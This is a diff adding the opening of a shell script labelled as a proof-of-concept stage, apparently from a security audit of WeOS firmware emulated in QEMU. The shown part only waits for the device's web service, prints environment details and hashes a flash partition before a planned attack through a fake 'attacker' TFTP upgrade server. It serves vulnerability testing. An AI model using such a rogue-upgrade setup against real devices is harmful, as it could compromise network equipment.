@@ -1,0 +1,31 @@
+# B10-10 PoC stage: runs in the vendor WeOS 5.8.2 (Dagger) guest after switch_root.
+# The "upgrade server" 10.0.2.2 is the QEMU slirp host address; its TFTP service is the auditor's fake server.
+export PATH=/sbin:/bin:/usr/sbin:/usr/bin
+exec </dev/null >/dev/console 2>&1
+trap '' HUP INT TERM PIPE
+wait_ready() {
+	n=0
+	while [ "$n" -lt 90 ]; do
+		netstat -lnt 2>/dev/null | grep -q ':80 ' && return 0
+		sleep 1
+		n=$((n+1))
+	done
+	return 1
+}
+rb() { echo 3 > /proc/sys/vm/drop_caches; head -c "$1" /dev/mtdblock3 | sha256sum | cut -c1-64; }
+run() {	# run <log> <cmd...> : run vendor tool, strip progress bars, print rc
+	tr '\r' '\n' < "$1" | grep -vE '% \||^[0-9]+%$' | grep -v '^ *$'
+	echo "rc=$2"
+}
+echo "=== B10-10 PoC stage loaded, waiting for vendor init (web listener) ==="
+wait_ready
+sleep 3
+echo "=== B10-10 PoC [0] environment ==="
+date -u
+uname -r
+cat /proc/mtd
+echo "active root: $(grep ' / ' /proc/mounts)"
+echo "platform: family=$(cat /boot/signature/family) product=$(cat /boot/signature/product)"
+echo "upgrade server: 10.0.2.2 (attacker, TFTP); client address: $(ip -4 addr show vlan1 2>/dev/null | grep inet | head -1)"
+mkdir -p /tmp/poc
+echo "Linux_backup sha256 BEFORE: $(rb $SZ_ORIG_BIN)   vendor image: $ORIG_BIN_SHA"
